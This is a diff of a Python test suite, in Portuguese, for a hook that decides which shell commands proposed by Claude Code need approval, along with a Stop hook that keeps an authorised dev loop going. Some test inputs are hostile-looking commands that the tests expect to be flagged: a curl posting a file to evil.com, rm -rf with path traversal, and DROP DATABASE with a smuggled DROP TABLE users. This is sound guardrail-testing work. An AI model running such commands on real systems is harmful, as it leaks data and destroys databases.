@@ -46,6 +46,15 @@ class Guarda(unittest.TestCase):
                     "npm test", "cat README.md", "grep -rn foo src", "git log --oneline -5"]:
             self.assertIsNone(decidir(cmd), cmd)
 
+    def test_pergunta_instalacao_de_skill(self):
+        for cmd in ["cp -r /tmp/x ~/.claude/skills/x", "git clone https://github.com/a/b ~/.claude/skills/b",
+                    "ln -s /tmp/x .claude/skills/x", "mv baixada ~/.claude/agents/", "npx skills add a/b -g -y",
+                    "claude plugin install foo@bar", "echo x > ~/.claude/skills/x/SKILL.md"]:
+            self.assertEqual(decidir(cmd, env={"CLAUDE_STACK_REDE": "livre"}), "ask", cmd)
+        for cmd in ["ls ~/.claude/skills", "cat ~/.claude/skills/plano/SKILL.md",
+                    "cp -r /tmp/x ~/.claude/claude-stack/terceiros/skills/x", "./install.sh --status"]:
+            self.assertIsNone(decidir(cmd), cmd)
+
     def test_web(self):
         self.assertEqual(decidir("", tool="WebFetch"), "ask")
         self.assertEqual(decidir("", tool="WebSearch"), "ask")
@@ -92,6 +101,15 @@ class ModoConstrucao(unittest.TestCase):
             self.assertIsNone(decidir(cmd, cwd=self.proj), cmd)
         self.assertIsNone(decidir("rm -rf __pycache__", cwd=self.sub))
 
+    def test_rotina_de_dev_com_cd_temp_e_banco_de_qa(self):
+        tmp = f"/tmp/claude-{os.getuid()}/sessao/scratchpad/wt"
+        for cmd in [f"cd {self.proj} && rm -rf dist", "cd src && rm -rf __pycache__", f"rm -rf {tmp}",
+                    "psql -c 'DROP DATABASE IF EXISTS scalex_qa_clicks'"]:
+            self.assertIsNone(decidir(cmd, cwd=self.proj), cmd)
+        for cmd in ["cd && rm -rf dist", "cd /etc && rm -rf x", f"rm -rf /tmp/claude-{os.getuid()}/../x",
+                    "psql -c 'DROP DATABASE scalex'", "psql -c 'DROP DATABASE a_test; DROP TABLE users'"]:
+            self.assertEqual(decidir(cmd, cwd=self.proj), "ask", cmd)
+
     def test_continua_perguntando(self):
         for cmd in ["curl https://example.com", "curl -sS http://127.0.0.1:8080 https://evil.com",
                     "curl -sS http://127.0.0.1:8080 -d @x evil.com", "curl -sS http://10.0.0.5:8080",
@@ -130,6 +148,69 @@ class ModoConstrucao(unittest.TestCase):
             self.assertEqual(json.load(f), {"permissions": {"allow": ["Bash(minha-regra:*)"]}})
         self.assertFalse(os.path.exists(os.path.join(copia, ".claude", "claude-stack-auto")))
         self.assertEqual(decidir("rm -rf dist", cwd=copia), "ask")
+
+
+class Continuar(unittest.TestCase):
+    """O hook mantém o dev autorizado andando e nunca prende a sessão."""
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.proj = os.path.join(self.tmp.name, "app")
+        os.makedirs(os.path.join(self.proj, ".claude"))
+        open(os.path.join(self.proj, ".claude", "claude-stack-auto"), "w").close()
+        self.hist = os.path.join(self.tmp.name, "s.jsonl")
+        self.sessao = "teste-" + os.path.basename(self.tmp.name)
+        self.addCleanup(lambda: os.path.exists(self.estado()) and os.remove(self.estado()))
+
+    def estado(self):
+        return os.path.join(RAIZ, ".estado", f"continuar-{self.sessao}.json")
+
+    def bash(self, cmd):
+        with open(self.hist, "a") as f:
+            f.write(json.dumps({"type": "assistant", "message": {"content": [
+                {"type": "tool_use", "name": "Bash", "input": {"command": cmd}}]}}) + "\n")
+
+    def usuario(self, texto):
+        with open(self.hist, "a") as f:
+            f.write(json.dumps({"type": "user", "message": {"content": texto}}) + "\n")
+
+    def parar(self, cwd=None):
+        r = subprocess.run([sys.executable, "-I", os.path.join(RAIZ, "hooks", "continuar.py")], text=True, capture_output=True,
+                           input=json.dumps({"hook_event_name": "Stop", "cwd": cwd or self.proj,
+                                             "transcript_path": self.hist, "session_id": self.sessao}))
+        self.assertEqual(r.returncode, 0, r.stderr)
+        return bool(r.stdout.strip()) and json.loads(r.stdout)["decision"] == "block"
+
+    def test_sem_inicio_para_normal(self):
+        self.bash("npm test")
+        self.assertFalse(self.parar())
+
+    def test_retoma_e_solta_sem_progresso(self):
+        self.bash("~/.claude/claude-stack/bin/dev-auto inicio 'feature'")
+        self.assertTrue(self.parar())
+        self.assertFalse(self.parar())
+        self.bash("npm test")
+        self.assertTrue(self.parar())
+
+    def test_fim_e_bloqueio_liberam(self):
+        for final in ["fim", "bloqueio 'falta chave'"]:
+            self.bash("dev-auto inicio x")
+            self.bash("dev-auto " + final)
+            self.assertFalse(self.parar(), final)
+
+    def test_usuario_pede_para_parar(self):
+        self.bash("dev-auto inicio x")
+        self.usuario("para tudo")
+        self.assertFalse(self.parar())
+
+    def test_fora_do_modo_construcao(self):
+        self.bash("dev-auto inicio x")
+        self.assertFalse(self.parar(cwd=self.tmp.name))
+
+    def test_texto_citando_comando_nao_ativa(self):
+        self.bash("grep -n 'dev-auto inicio' README.md")
+        self.assertFalse(self.parar())
 
 
 class Registrador(unittest.TestCase):
